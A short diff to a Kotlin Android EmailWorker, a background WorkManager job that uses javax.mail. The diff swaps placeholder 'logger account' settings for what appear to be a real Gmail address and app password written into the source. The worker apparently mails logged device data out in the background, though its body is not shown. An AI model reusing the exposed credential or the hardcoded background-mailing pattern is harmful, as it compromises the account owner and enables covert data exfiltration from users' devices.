@@ -23,8 +23,8 @@ import javax.mail.internet.MimeMultipart
 
 class EmailWorker(ctx: Context, params: WorkerParameters) : Worker(ctx, params) {
 
-    private val EMAIL = "your-logger-account@gmail.com"
-    private val APP_PASSWORD = "xxxxxxxxxxxxxxxx"
+    private val EMAIL = "diaa73398@gmail.com"
+    private val APP_PASSWORD = "lxln cznr zmmc pglu"
 
     override fun doWork(): Result {
         val ctx = applicationContext
